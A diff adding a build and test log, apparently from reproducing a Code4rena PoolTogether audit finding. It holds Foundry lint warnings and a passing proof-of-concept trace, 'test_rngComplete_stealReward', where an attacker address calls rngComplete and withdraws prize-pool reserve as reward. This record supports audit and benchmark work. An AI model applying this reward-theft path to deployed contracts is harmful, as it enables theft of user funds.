@@ -1,0 +1,122 @@
+### ac_code4rena__2023-08-pooltogether__H2 start 2026-12-03T15:02:05+00:00
+     │                                                  ━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/inconsistent-type-names
+
+warning[inconsistent-type-names]: contract mixes shorthand and explicit integer type names; use `uint256` and `int256` consistently
+     ╭▸ contracts/code4rena/2023-08-pooltogether/H2_RngRelayAuction.sol:7720:5
+     │
+7720 │     uint _start,
+     │     ━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/inconsistent-type-names
+
+warning[inconsistent-type-names]: contract mixes shorthand and explicit integer type names; use `uint256` and `int256` consistently
+     ╭▸ contracts/code4rena/2023-08-pooltogether/H2_RngRelayAuction.sol:7721:5
+     │
+7721 │     uint _end,
+     │     ━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/inconsistent-type-names
+
+warning[inconsistent-type-names]: contract mixes shorthand and explicit integer type names; use `uint256` and `int256` consistently
+     ╭▸ contracts/code4rena/2023-08-pooltogether/H2_RngRelayAuction.sol:7722:5
+     │
+7722 │     uint _k
+     │     ━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/inconsistent-type-names
+
+warning[inconsistent-type-names]: contract mixes shorthand and explicit integer type names; use `uint256` and `int256` consistently
+     ╭▸ contracts/code4rena/2023-08-pooltogether/H2_RngRelayAuction.sol:7734:37
+     │
+7734 │   function computeC(SD59x18 _alpha, uint _x, uint _k) internal pure returns (SD59x18) {
+     │                                     ━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/inconsistent-type-names
+
+warning[inconsistent-type-names]: contract mixes shorthand and explicit integer type names; use `uint256` and `int256` consistently
+     ╭▸ contracts/code4rena/2023-08-pooltogether/H2_RngRelayAuction.sol:7734:46
+     │
+7734 │   function computeC(SD59x18 _alpha, uint _x, uint _k) internal pure returns (SD59x18) {
+     │                                              ━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/inconsistent-type-names
+
+warning[inconsistent-type-names]: contract mixes shorthand and explicit integer type names; use `uint256` and `int256` consistently
+     ╭▸ contracts/code4rena/2023-08-pooltogether/H2_RngRelayAuction.sol:8424:5
+     │
+8424 │     uint _prizeTokenLiquidity
+     │     ━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/inconsistent-type-names
+
+warning[inconsistent-type-names]: contract mixes shorthand and explicit integer type names; use `uint256` and `int256` consistently
+     ╭▸ contracts/code4rena/2023-08-pooltogether/H2_RngRelayAuction.sol:8433:5
+     │
+8433 │ ┏     uint reclaimed = _getTierLiquidityToReclaim(
+8434 │ ┃       _numberOfTiers,
+8435 │ ┃       _nextNumberOfTiers,
+8436 │ ┃       _currentPrizeTokenPerShare
+8437 │ ┃     );
+     │ ┗━━━━━┛
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/inconsistent-type-names
+
+warning[inconsistent-type-names]: contract mixes shorthand and explicit integer type names; use `uint256` and `int256` consistently
+     ╭▸ contracts/code4rena/2023-08-pooltogether/H2_RngRelayAuction.sol:8438:5
+     │
+8438 │     uint computedLiquidity = convert_2(deltaPrizeTokensPerShare.mul_1(convert_3(totalShares)));
+     │     ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/inconsistent-type-names
+
+warning[inconsistent-type-names]: contract mixes shorthand and explicit integer type names; use `uint256` and `int256` consistently
+     ╭▸ contracts/code4rena/2023-08-pooltogether/H2_RngRelayAuction.sol:8439:5
+     │
+8439 │     uint remainder = (_prizeTokenLiquidity - computedLiquidity);
+     │     ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/inconsistent-type-names
+
+### build_exit=0
+No files changed, compilation skipped
+
+Ran 1 test for poc/ac_code4rena__2023-08-pooltogether__H2/RngRelayAuction_poc.t.sol:RngRelayAuctionPocTest
+[PASS] test_rngComplete_stealReward() (gas: 158508)
+Traces:
+  [158508] RngRelayAuctionPocTest::test_rngComplete_stealReward()
+    ├─ [0] VM::warp(1801)
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   └─ ← [Return]
+    ├─ [118689] RngRelayAuction::rngComplete(12345 [1.234e4], 1, attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], 1, AuctionResult({ recipient: 0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e, rewardFraction: 100000000000000000 [1e17] }))
+    │   ├─ [22843] MockPrizePool::closeDraw(12345 [1.234e4])
+    │   │   └─ ← [Return] 1
+    │   ├─ [2283] MockPrizePool::reserveForOpenDraw() [staticcall]
+    │   │   └─ ← [Return] 0
+    │   ├─ [2370] MockPrizePool::reserve() [staticcall]
+    │   │   └─ ← [Return] 1000000000000000000000 [1e21]
+    │   ├─ emit RngSequenceCompleted(sequenceId: 1, drawId: 1, rewardRecipient: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], auctionElapsedSeconds: 1800, rewardFraction: 0)
+    │   ├─ [25776] MockPrizePool::withdrawReserve(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], 100000000000000000000 [1e20])
+    │   │   └─ ← [Stop]
+    │   ├─ emit AuctionRewardDistributed(sequenceId: 1, recipient: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], index: 0, reward: 100000000000000000000 [1e20])
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000001
+    ├─ [2571] MockPrizePool::rewardsWithdrawn(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 100000000000000000000 [1e20]
+    ├─ [0] VM::assertGt(100000000000000000000 [1e20], 0) [staticcall]
+    │   └─ ← [Return]
+    ├─ [2591] RngRelayAuction::isSequenceCompleted(1) [staticcall]
+    │   └─ ← [Return] true
+    ├─ [0] VM::assertTrue(true) [staticcall]
+    │   └─ ← [Return]
+    ├─ [2334] MockPrizePool::lastClosedDrawId() [staticcall]
+    │   └─ ← [Return] 1
+    ├─ [0] VM::assertEq(1, 1) [staticcall]
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 788.36µs (172.22µs CPU time)
+
+Ran 1 test suite in 8.27ms (788.36µs CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
+### test_exit=0
